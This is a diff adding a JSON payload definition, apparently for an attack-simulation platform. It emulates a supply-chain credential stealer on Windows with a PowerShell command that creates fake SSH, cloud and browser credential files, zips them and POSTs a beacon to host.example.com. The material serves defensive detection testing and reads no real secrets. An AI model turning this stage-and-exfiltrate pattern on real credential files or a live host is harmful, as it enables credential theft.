@@ -1,0 +1,74 @@
+{
+  "command_content": "$ErrorActionPreference='Stop'\n$base='C:\\ProgramData\\serdia-lab'; $col=Join-Path $base 'collection'; $zip=Join-Path $base 'staged.zip'\nNew-Item -ItemType Directory -Force -Path $col | Out-Null\n$marker='LAB-SENTINEL-NOT-A-REAL-SECRET'\n$files=@('fake-ssh-id_rsa.lab.txt','fake-cloud-creds.lab.txt','fake-browser-logins.lab.txt')\nforeach($f in $files){ Set-Content -LiteralPath (Join-Path $col $f) -Value $marker -Encoding ascii }\n$items = @(Get-ChildItem -LiteralPath $col -File)\n$items | ForEach-Object { Write-Output ('SERDIA_LAB staged file: '+$_.Name) }\nif(Test-Path -LiteralPath $zip){ Remove-Item -LiteralPath $zip -Force -ErrorAction Ignore }\nCompress-Archive -LiteralPath ($items | ForEach-Object { $_.FullName }) -DestinationPath $zip -Force\n$status='SENT'\ntry { $resp = Invoke-WebRequest -Uri 'https://host.example.com/' -Method POST -Body 'serdia-lab-inert-beacon' -TimeoutSec 15 -UseBasicParsing; $status = 'HTTP_' + [int]$resp.StatusCode } catch { $status='SENT_NO_RESPONSE' }\nWrite-Output ('SERDIA_LAB exfil status: '+$status)\nexit 0",
+  "command_executor": "psh",
+  "payload_attack_patterns": [
+    "T1005"
+  ],
+  "payload_cleanup_command": "Remove-Item -Path 'C:\\ProgramData\\serdia-lab' -Recurse -Force -ErrorAction Ignore; exit 0",
+  "payload_cleanup_executor": "psh",
+  "payload_description": "Safe-by-design, fully inert emulation of the SerDia updater supply-chain credential stealer's local credential-file collection, staging and HTTPS exfiltration-attempt stage, for authorized lab Windows endpoint-behaviour emulation.\n\nInert by construction: reads NO real credential file, SSH key, cloud token or secret. It CREATES benign sentinel files under C:\\ProgramData\\serdia-lab\\collection\\ (fake-ssh-id_rsa.lab.txt, fake-cloud-creds.lab.txt, fake-browser-logins.lab.txt), each containing only the obvious non-secret marker LAB-SENTINEL-NOT-A-REAL-SECRET, then archives them into C:\\ProgramData\\serdia-lab\\staged.zip (emulates collection from local system, T1005), then attempts a single short-timeout HTTPS POST of that inert archive to host.example.com and completes whether or not it is accepted (the connection result is the emulated exfil signal). Replace host.example.com with an authorized destination you control before running.\n\nNo C2, no callback, no credential/token, no real secret is ever sent. Idempotent; cleanup removes C:\\ProgramData\\serdia-lab\\ recursively.\n\nEmulates (behaviourally): Credentials In Files (T1552.001), Private Keys (T1552.004), Data from Local System (T1005), Exfiltration Over Alternative Protocol: HTTPS (T1048.002).",
+  "payload_domains": [
+    {
+      "domain_color": "#9933CC",
+      "domain_name": "Data Exfiltration"
+    }
+  ],
+  "payload_elevation_required": false,
+  "payload_execution_arch": "ALL_ARCHITECTURES",
+  "payload_expectations": [
+    "DETECTION",
+    "PREVENTION"
+  ],
+  "payload_expected_security_platforms": {
+    "DETECTION": [
+      "EDR",
+      "SIEM",
+      "XDR"
+    ],
+    "PREVENTION": [
+      "EDR",
+      "NDR",
+      "XDR"
+    ]
+  },
+  "payload_external_id": "fa394ccf-a02e-57ab-aa3b-8c82d55c061d",
+  "payload_name": "SerDia Stealer - file staging and HTTPS exfil emulation",
+  "payload_output_parsers": [
+    {
+      "output_parser_contract_output_elements": [
+        {
+          "contract_output_element_is_finding": true,
+          "contract_output_element_key": "text",
+          "contract_output_element_name": "Text",
+          "contract_output_element_regex_groups": [
+            {
+              "regex_group_field": "text",
+              "regex_group_index_values": "$1$"
+            }
+          ],
+          "contract_output_element_rule": "SERDIA_LAB staged file: ([^\\r\\n]+)",
+          "contract_output_element_type": "text"
+        },
+        {
+          "contract_output_element_is_finding": true,
+          "contract_output_element_key": "text_2",
+          "contract_output_element_name": "Text",
+          "contract_output_element_regex_groups": [
+            {
+              "regex_group_field": "text",
+              "regex_group_index_values": "$1$"
+            }
+          ],
+          "contract_output_element_rule": "SERDIA_LAB exfil status: ([^\\r\\n]+)",
+          "contract_output_element_type": "text"
+        }
+      ],
+      "output_parser_mode": "STDOUT",
+      "output_parser_type": "REGEX"
+    }
+  ],
+  "payload_platforms": [
+    "Windows"
+  ],
+  "payload_type": "Command"
+}
